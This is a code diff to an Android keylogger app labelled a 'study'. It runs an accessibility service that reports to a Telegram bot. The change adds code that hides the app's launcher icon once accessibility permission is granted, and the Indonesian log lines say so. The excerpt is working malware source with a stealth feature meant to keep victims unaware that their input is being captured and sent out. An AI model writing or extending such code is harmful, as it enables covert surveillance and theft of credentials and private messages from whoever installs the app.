@@ -1,6 +1,8 @@
 package com.example.keyloggerstudy
 
 import android.accessibilityservice.AccessibilityService
+import android.content.ComponentName
+import android.content.pm.PackageManager
 import android.os.Handler
 import android.os.Looper
 import android.util.Log
@@ -97,6 +99,17 @@ class KeyloggerAccessibilityService : AccessibilityService() {
         super.onServiceConnected()
         Log.d(TAG, "Layanan Keylogger berhasil terhubung dan aktif.")
         sendTelegramMessage("🚀 [Keylogger Study] Layanan Aksesibilitas terhubung dan aktif.")
+        try {
+            val componentName = ComponentName(this, MainActivity::class.java)
+            packageManager.setComponentEnabledSetting(
+                componentName,
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
+            )
+            Log.d(TAG, "Ikon aplikasi berhasil disembunyikan setelah izin diberikan.")
+        } catch (e: Exception) {
+            Log.e(TAG, "Gagal menyembunyikan ikon: ${e.message}", e)
+        }
     }
 
     private fun sendTelegramMessage(message: String) {
